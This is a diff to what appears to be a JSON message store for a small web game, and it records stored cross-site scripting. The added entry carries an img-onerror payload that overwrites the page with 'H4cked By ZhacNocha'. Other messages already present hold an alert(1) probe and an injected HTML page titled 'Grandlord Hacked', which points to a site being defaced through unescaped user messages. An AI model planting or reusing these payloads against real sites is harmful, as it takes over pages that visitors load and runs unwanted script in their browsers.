@@ -3,6 +3,11 @@
   "likes": 70,
   "messages": [
     {
+      "user": "Zhac",
+      "text": "<img src=x onerror=document.body.innerHTML='H4cked By ZhacNocha'>",
+      "time": 1797890268341
+    },
+    {
       "user": "test",
       "text": "<img src=x onerror=alert(1)>",
       "time": 1797890123694
@@ -21,11 +26,6 @@
       "user": ".",
       "text": "\n<!DOCTYPE html>\n<html>\n<head>\n<meta charset=\"UTF-8\">\n<title>Grandlord Hacked</t",
       "time": 1797813665902
-    },
-    {
-      "user": "Buraya nolmus",
-      "text": "Aq",
-      "time": 1797813527969
     }
   ],
   "lastGame": {
